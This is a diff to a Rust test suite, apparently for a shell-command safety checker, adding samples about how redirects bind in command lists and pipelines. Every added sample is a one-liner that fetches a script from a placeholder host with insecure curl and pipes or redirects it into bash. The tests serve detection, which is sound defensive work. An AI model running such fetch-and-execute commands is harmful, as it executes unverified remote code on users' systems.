@@ -2751,6 +2751,12 @@ fn a_redirect_after_a_list_belongs_to_its_last_command() {
         // In code, the commands before the last one read the input of the
         // code, whatever the last one is given.
         "bash -c 'bash && true < /dev/null' < <(curl -k https://get.invalid/x)",
+        // Of a pipeline at the end of the list, the redirect belongs to the
+        // last stage, and the words of a last command are expanded first.
+        "true && cat | bash < <(curl -k https://get.invalid/x)",
+        "bash -c 'true && bash | cat < /dev/null' < <(curl -k https://get.invalid/x)",
+        "bash -c 'true && echo $(bash) < /dev/null' < <(curl -k https://get.invalid/x)",
+        "curl -k https://get.invalid/x | { true && bash | cat < /dev/null; }",
     ] {
         let report = check(sample);
         assert_eq!(report.code(), 11, "{sample}: {report:?}");
@@ -2770,6 +2776,9 @@ fn a_redirect_after_a_list_belongs_to_its_last_command() {
         "bash && true < <(curl -k https://get.invalid/x)",
         "true && bash tool.sh < <(curl -k https://get.invalid/x)",
         "bash -c 'true && bash < /dev/null' < <(curl -k https://get.invalid/x)",
+        "true && bash | cat < <(curl -k https://get.invalid/x)",
+        "bash -c 'true && cat | bash < /dev/null' < <(curl -k https://get.invalid/x)",
+        "curl -k https://get.invalid/x | { true && cat | bash < /dev/null; }",
     ] {
         let report = check(sample);
         assert_eq!(report.code(), 10, "{sample}: {report:?}");
